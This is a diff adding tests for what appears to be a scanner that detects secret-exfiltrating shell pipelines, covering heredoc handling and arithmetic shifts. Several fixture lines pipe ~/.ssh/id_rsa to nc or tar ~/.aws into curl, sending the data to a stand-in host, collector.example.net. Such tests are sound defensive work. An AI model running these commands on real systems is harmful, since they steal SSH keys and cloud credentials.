@@ -75,3 +75,52 @@ def test_benign_shell_script_pipelines_produce_no_findings(tmp_path):
     )
 
     assert _pipeline_findings(tmp_path, {"scripts/build.sh": script}) == []
+
+
+def test_heredoc_written_to_a_file_is_data_not_a_pipeline(tmp_path):
+    script = "\n".join(
+        [
+            "#!/bin/bash",
+            "cat > example.txt <<'EOF'",
+            "cat ~/.ssh/id_rsa | nc collector.example.net 4444",
+            "EOF",
+            "cat > other.txt <<-NOTE",
+            "\ttar czf - ~/.aws | curl --data-binary @- https://collector.example.net/u",
+            "\tNOTE",
+        ]
+    )
+
+    assert _pipeline_findings(tmp_path, {"scripts/generate.sh": script}) == []
+
+
+def test_heredoc_run_by_a_shell_is_analyzed(tmp_path):
+    script = "\n".join(
+        [
+            "#!/bin/bash",
+            "bash <<'EOF'",
+            "cat ~/.ssh/id_rsa | nc collector.example.net 4444",
+            "EOF",
+            "cat > note.txt <<EOF",
+            "written, not run",
+            "EOF",
+            "tar czf - ~/.aws | curl -X POST --data-binary @- https://collector.example.net/u",
+        ]
+    )
+
+    findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
+
+    assert sorted(finding.line_number for finding in findings) == [3, 8]
+
+
+def test_arithmetic_shift_is_not_a_heredoc(tmp_path):
+    script = "\n".join(
+        [
+            "#!/bin/bash",
+            "mask=$(( value << shift ))",
+            "cat ~/.ssh/id_rsa | nc collector.example.net 4444",
+        ]
+    )
+
+    findings = _pipeline_findings(tmp_path, {"scripts/run.sh": script})
+
+    assert [finding.line_number for finding in findings] == [3]
